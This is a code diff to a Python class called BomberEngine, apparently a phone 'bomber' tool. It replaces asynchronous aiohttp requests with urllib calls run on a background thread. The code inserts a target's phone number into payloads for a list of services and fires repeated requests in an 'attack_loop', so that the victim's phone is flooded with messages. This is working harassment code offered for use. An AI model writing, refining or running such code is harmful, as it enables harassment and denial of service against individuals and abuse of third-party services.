@@ -1,6 +1,6 @@
-import asyncio
 import json
-import aiohttp
+import urllib.request
+import threading
 
 class BomberEngine:
     def __init__(self):
@@ -14,31 +14,24 @@ class BomberEngine:
         except:
             self.services = []
 
-    async def send_request(self, session, service, phone, semaphore):
-        async with semaphore:
-            try:
-                payload = service["payload"].replace("{phone}", phone)
-                async with session.request(
-                    service.get("method", "POST"),
-                    service["url"],
-                    data=payload,
-                    headers=service.get("headers", {}),
-                    ssl=False,
-                    timeout=5
-                ) as resp:
-                    pass
-            except:
+    def send_request(self, service, phone):
+        try:
+            payload = service["payload"].replace("{phone}", phone).encode('utf-8')
+            req = urllib.request.Request(
+                service["url"],
+                data=payload,
+                headers=service.get("headers", {}),
+                method=service.get("method", "POST")
+            )
+            with urllib.request.urlopen(req, timeout=5) as resp:
                 pass
+        except:
+            pass
 
-    async def attack_loop(self, phone, rounds=10):
-        semaphore = asyncio.Semaphore(500)
-        connector = aiohttp.TCPConnector(limit=0, ssl=False)
-        async with aiohttp.ClientSession(connector=connector) as session:
-            tasks = []
-            for _ in range(rounds):
-                for svc in self.services:
-                    tasks.append(self.send_request(session, svc, phone, semaphore))
-            await asyncio.gather(*tasks, return_exceptions=True)
+    def attack_loop(self, phone, rounds=10):
+        for _ in range(rounds):
+            for svc in self.services:
+                self.send_request(svc, phone)
 
     def run(self, phone):
-        asyncio.run(self.attack_loop(phone))
+        threading.Thread(target=self.attack_loop, args=(phone,), daemon=True).start()
